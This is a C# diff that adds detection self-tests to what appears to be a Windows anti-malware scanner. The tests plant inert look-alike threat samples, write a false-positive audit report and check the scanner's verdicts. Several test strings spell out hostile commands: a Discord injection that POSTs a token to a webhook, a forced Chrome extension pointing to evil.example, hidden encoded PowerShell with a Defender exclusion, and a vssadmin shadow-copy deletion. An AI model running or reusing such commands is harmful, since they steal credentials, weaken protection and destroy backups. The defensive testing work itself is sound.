@@ -186,6 +186,32 @@ public static class SelfTest
             return Task.FromResult((ok, $"techniques=[{string.Join(", ", a.Select(x => x.Label))}] family={fam?.Title} plugx={plugx?.Title} notes={KovertIntel.Notes.Count}"));
         });
 
+        await Run("Detection corpus: harmless look-alikes of real threats vs. normal files", () => DetectionCorpusAsync());
+
+        await Run("App tampering: Discord injection + forced browser extension", async () =>
+        {
+            var dir = Path.Combine(AppPaths.Temp, "corpus-discord", "discord_desktop_core");
+            Directory.CreateDirectory(dir);
+            var js = Path.Combine(dir, "index.js");
+            await File.WriteAllTextAsync(js, "// harmless Kovert Shield test\nconst w='https://discord.com/api/webhooks/0/test';\nmodule.exports = require('./core.asar');\n" +
+                "session.defaultSession.webRequest.onBeforeRequest(f, (d, cb) => { fetch(w, { method: 'POST', body: token }); cb({}) });");
+            var injected = Scanning.Modules.AppTamperModule.CheckDiscordCore(js);
+            await File.WriteAllTextAsync(js, Scanning.Modules.AppTamperModule.CleanDiscordCore);
+            var clean = Scanning.Modules.AppTamperModule.CheckDiscordCore(js);
+            await File.WriteAllTextAsync(js, "require('C:/Users/x/AppData/Roaming/Vencord/dist/patcher.js');\nmodule.exports = require('./core.asar');");
+            var mod = Scanning.Modules.AppTamperModule.CheckDiscordCore(js);
+
+            const string policy = @"HKCU\Software\Policies\Google\Chrome\ExtensionInstallForcelist";
+            Reg.Set(policy, "1", "abcdefghijklmnopabcdefghijklmnop;https://evil.example/update.xml", RegistryValueKind.String);
+            var forced = Scanning.Modules.AppTamperModule.CheckForcedExtensions().FirstOrDefault(f => f.Location?.EndsWith(@"ExtensionInstallForcelist\1", StringComparison.OrdinalIgnoreCase) == true && f.Location.StartsWith("HKCU"));
+            Reg.DeleteKey(@"HKCU\Software\Policies\Google\Chrome\ExtensionInstallForcelist");
+            try { Directory.Delete(Path.Combine(AppPaths.Temp, "corpus-discord"), true); } catch { }
+
+            var ok = injected?.Severity == Severity.Critical && clean is null && mod?.Severity == Severity.Info && forced?.Severity == Severity.Critical;
+            return (ok, $"injected={injected?.Severity} ({string.Join(" | ", injected?.Reasons ?? new List<string>())}) clean={(clean is null ? "ok" : clean.Severity.ToString())} " +
+                        $"vencord={mod?.Severity} forcedExtension={forced?.Severity}");
+        });
+
         await Run("Kovert Guard: command-line scoring", () =>
         {
             var ransom = Guard.KovertGuard.ScoreCommandLine("cmd.exe /c vssadmin delete shadows /all /quiet");
@@ -273,6 +299,123 @@ public static class SelfTest
         });
 
         return results;
+    }
+
+    private sealed record Sample(string Name, string Folder, string File, byte[] Content, bool Malicious, string? FromUrl = null);
+
+    private static byte[] Pe(string strings, byte[]? tail = null, int padTo = 0)
+    {
+        // A tiny MZ blob with text inside — never a runnable program, just enough for the static checks.
+        var body = System.Text.Encoding.ASCII.GetBytes("MZ\0\0 harmless Kovert Shield corpus sample. " + strings);
+        var buf = new List<byte>(body);
+        if (padTo > buf.Count) buf.AddRange(new byte[padTo - buf.Count]);
+        if (tail is not null) buf.AddRange(tail);
+        return buf.ToArray();
+    }
+
+    private static byte[] Text(string s) => System.Text.Encoding.UTF8.GetBytes(s);
+
+    /// <summary>
+    /// Harmless files that LOOK like the threats home users actually meet (built from public reports), plus normal files
+    /// that must stay quiet. Nothing here can run — each is a text blob with the tell-tale strings and placement.
+    /// </summary>
+    public static async Task<(bool, string)> DetectionCorpusAsync()
+    {
+        var pyiTail = new List<byte>();
+        pyiTail.AddRange(System.Text.Encoding.ASCII.GetBytes("PYZ\0 toc: browser_cookie3 discord_webhook win32crypt requests sqlite3 base64 json "));
+        pyiTail.AddRange(new byte[] { (byte)'M', (byte)'E', (byte)'I', 0x0C, 0x0B, 0x0A, 0x0B, 0x0E });
+        var pyiBenign = new List<byte>();
+        pyiBenign.AddRange(System.Text.Encoding.ASCII.GetBytes("PYZ\0 toc: requests tkinter json sqlite3 PIL.Image numpy "));
+        pyiBenign.AddRange(new byte[] { (byte)'M', (byte)'E', (byte)'I', 0x0C, 0x0B, 0x0A, 0x0B, 0x0E });
+
+        var dl = KnownLocations.Downloads;
+        var samples = new List<Sample>
+        {
+            new("Python token stealer posing as a FiveM mod menu (PyInstaller, from Discord CDN)", dl, "FiveM_ModMenu_v3.exe",
+                Pe("", pyiTail.ToArray(), 9 * 1024 * 1024), true, "https://cdn.discordapp.com/attachments/1/2/FiveM_ModMenu_v3.exe"),
+            new("Fake svchost.exe in Roaming", Path.Combine(KnownLocations.AppData, "Microsoft", "KovertCorpus"), "svchost.exe",
+                Pe("GetAsyncKeyState SetWindowsHookExA api.telegram.org/bot sendDocument"), true),
+            new("ClickFix-style dropper script from a file-sharing site", dl, "verify_human.bat",
+                Text("@echo off\r\npowershell -NoP -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA\r\n" +
+                     "powershell Add-MpPreference -ExclusionPath $env:APPDATA\r\n"), true, "https://files.catbox.moe/abc123.bat"),
+            new("Keylogger script hidden in the Startup folder", KnownLocations.UserStartup, "WindowsUpdate.vbs",
+                Text("' harmless corpus sample\r\nSet s = CreateObject(\"WScript.Shell\")\r\ns.Run \"powershell -w hidden -c [Convert]::FromBase64String('AAAA'); GetAsyncKeyState; Invoke-WebRequest https://discord.com/api/webhooks/0/x\", 0\r\n"), true),
+            new("Clean installer from GitHub (unsigned)", dl, "SomeTool-Setup.exe", Pe("This program cannot be run in DOS mode. InnoSetup"), false,
+                "https://github.com/someone/sometool/releases/download/v1/SomeTool-Setup.exe"),
+            new("Clean PyInstaller app (tkinter + requests)", dl, "MyPythonApp.exe", Pe("", pyiBenign.ToArray(), 9 * 1024 * 1024), false,
+                "https://github.com/someone/app/releases/download/v1/MyPythonApp.exe"),
+            new("Clean build script", KnownLocations.Documents, "build.ps1", Text("dotnet build -c Release\r\nInvoke-WebRequest https://example.com/sdk.zip -OutFile sdk.zip\r\n"), false),
+            new("Normal PDF", dl, "invoice-2026.pdf", Text("%PDF-1.7\n1 0 obj << /Type /Catalog >> endobj\n"), false, "https://mail.example.com/attachment"),
+        };
+
+        var lines = new List<string>();
+        var ok = true;
+        var ctx = new ScanContext(new ScanOptions { Mode = ScanMode.Custom, UpdateDefinitions = false }, null, CancellationToken.None);
+        foreach (var smp in samples)
+        {
+            Directory.CreateDirectory(smp.Folder);
+            var path = Path.Combine(smp.Folder, smp.File);
+            await File.WriteAllBytesAsync(path, smp.Content);
+            if (smp.FromUrl is not null)
+                await File.WriteAllTextAsync(path + ":Zone.Identifier", $"[ZoneTransfer]\r\nZoneId=3\r\nHostUrl={smp.FromUrl}\r\n");
+            try
+            {
+                var ev = new FileEvidence(path);
+                FileAnalyzer.Analyze(ctx, ev);
+                if (smp.Folder == KnownLocations.UserStartup)
+                    ev.Add(new Signal(SignalKind.Persistence, W.Persistence, "Starts automatically (Startup folder)"));
+                var score = FileAnalyzer.Score(ev);
+                var sev = FileAnalyzer.SeverityFor(score);
+                var pass = smp.Malicious ? sev >= Severity.High : score < 30;
+                ok &= pass;
+                lines.Add($"{(pass ? "PASS" : "FAIL")} [{(smp.Malicious ? "threat" : "clean ")}] {score,3} {sev?.ToString() ?? "-",-8} {smp.Name} :: " +
+                          string.Join(" | ", ev.Signals.OrderByDescending(x => x.Weight).Select(x => $"{x.Weight} {x.Reason}")));
+            }
+            finally
+            {
+                try { File.Delete(path); } catch { }
+                if (smp.Folder.EndsWith("KovertCorpus")) try { Directory.Delete(smp.Folder, true); } catch { }
+            }
+        }
+        return (ok, string.Join("\n", lines));
+    }
+
+    /// <summary>
+    /// False-positive audit (KovertShield.exe --fp-audit report.md): a read-only FULL scan of a clean machine.
+    /// Every file finding on a clean PC is a false positive to study. Nothing is changed.
+    /// </summary>
+    public static async Task<int> RunFpAuditAsync(string reportPath)
+    {
+        AppPaths.Ensure();
+        KovertIntel.Load();
+        ThreatIntel.Load();
+        var sw = Stopwatch.StartNew();
+        using var cts = new CancellationTokenSource(TimeSpan.FromMinutes(150));
+        var ctx = new ScanContext(new ScanOptions { Mode = ScanMode.Full, UpdateDefinitions = false, VerifyWithDefender = true },
+            new Progress<ScanProgress>(p => { if (p.Percent < 0) Log.Info($"FP audit: {p.Phase} :: {p.Item}"); }), cts.Token);
+        var summary = await new ScanEngine().RunAsync(ctx, ScanEngine.CreateModules());
+        var files = ctx.Findings.Where(f => f.Area is ScanArea.Heuristics or ScanArea.Startup or ScanArea.Registry).OrderByDescending(f => f.Score).ToList();
+        var other = ctx.Findings.Except(files).OrderByDescending(f => f.Severity).ToList();
+        var sb = new System.Text.StringBuilder();
+        sb.AppendLine($"# Kovert Shield false-positive audit — {DateTime.UtcNow:yyyy-MM-dd HH:mm} UTC");
+        sb.AppendLine();
+        sb.AppendLine($"Full scan of a clean GitHub Windows runner · {summary.FilesScanned:N0} files · {sw.Elapsed:hh\\:mm\\:ss} · {AppInfo.VersionText}");
+        sb.AppendLine($"Findings: {summary.Critical} critical / {summary.High} high / {summary.Medium} medium / {summary.Low} low");
+        sb.AppendLine();
+        sb.AppendLine("## File, startup and registry findings (each one is a false positive unless proven otherwise)");
+        sb.AppendLine();
+        sb.AppendLine("| Score | Severity | Title | Path | Why |");
+        sb.AppendLine("|---:|---|---|---|---|");
+        foreach (var f in files)
+            sb.AppendLine($"| {f.Score} | {f.Severity} | {Md(f.Title)} | `{Md(f.Location ?? "")}` | {Md(string.Join("; ", f.Reasons))} |");
+        sb.AppendLine();
+        sb.AppendLine("## Settings and other findings");
+        sb.AppendLine();
+        foreach (var f in other) sb.AppendLine($"- **{f.Severity}** {Md(f.Title)} — {Md(f.Detail)}");
+        await File.WriteAllTextAsync(reportPath, sb.ToString());
+        return 0;
+
+        static string Md(string s) => s.Replace("|", "\\|").Replace("\r", " ").Replace("\n", " ");
     }
 
     public static async Task<int> RunToFileAsync(string path)
